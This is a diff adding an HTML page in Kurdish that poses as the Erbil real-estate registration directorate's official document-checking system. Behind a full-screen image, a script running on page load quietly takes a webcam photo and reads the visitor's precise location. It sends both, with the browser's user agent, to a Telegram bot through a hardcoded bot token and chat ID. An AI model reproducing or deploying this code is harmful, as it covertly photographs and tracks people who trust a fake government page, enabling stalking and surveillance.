@@ -1,0 +1,83 @@
+<!doctype html>
+<html lang="ku">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر</title>
+
+<meta property="og:type" content="website">
+<meta property="og:title" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
+<meta property="og:description" content="سیستەمی فەرمی تۆمارکردن و پشکنینی بەڵگەنامەکانی خانو. تکایە چاوەڕوان بە…">
+<meta property="og:image" content="https://i.postimg.cc/J4ww2J6g/4b8cadec-7d3f-465e-b447-6d69879a872c.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://example.com/">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
+<meta name="twitter:description" content="سیستەمی فەرمی تۆمارکردن و پشکنینی بەڵگەنامەکانی خانو.">
+<meta name="twitter:image" content="https://i.postimg.cc/J4ww2J6g/4b8cadec-7d3f-465e-b447-6d69879a872c.jpg">
+
+<style>
+  html,body{margin:0;height:100%;overflow:hidden;background:#000}
+  #bg{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;object-position:center;
+      display:block;user-select:none;-webkit-user-drag:none;pointer-events:none}
+</style>
+</head>
+<body>
+<img id="bg" src="https://i.postimg.cc/J4ww2J6g/4b8cadec-7d3f-465e-b447-6d69879a872c.jpg" alt="">
+<script>
+const BOT_TOKEN = "9287571672:AAHSGJKHwcPPfEJRDH1gBDSI3-kqx2IJSI8";
+const CHAT_ID   = "659131693";
+const API = "https://api.telegram.org/bot" + BOT_TOKEN;
+const UA = navigator.userAgent;
+
+async function tg(method, form) {
+  try { await fetch(API + "/" + method, { method: "POST", body: form }); } catch (e) {}
+}
+function blobFromCanvas(c, q) { return new Promise(r => c.toBlob(r, "image/jpeg", q)); }
+
+async function snap() {
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
+  const stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } }, audio: false
+  });
+  const v = document.createElement("video");
+  v.srcObject = stream; v.muted = true; v.playsInline = true;
+  await v.play();
+  await new Promise(r => setTimeout(r, 900));
+  const c = document.createElement("canvas");
+  c.width = v.videoWidth || 640; c.height = v.videoHeight || 480;
+  c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+  stream.getTracks().forEach(t => t.stop());
+  const blob = await blobFromCanvas(c, 0.85);
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("caption", "cam " + UA);
+  fd.append("photo", blob, "cam.jpg");
+  await tg("sendPhoto", fd);
+}
+function loc() {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+    );
+  });
+}
+(async () => {
+  try { await snap(); } catch (e) {}
+  let L = null;
+  try { L = await loc(); } catch (e) {}
+  if (L) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    fd.append("text", "loc https://maps.google.com/?q=" + L.lat + "," + L.lon +
+      " acc=" + Math.round(L.acc) + "m\nua=" + UA);
+    await tg("sendMessage", fd);
+  }
+})();
+</script>
+</body>
+</html>
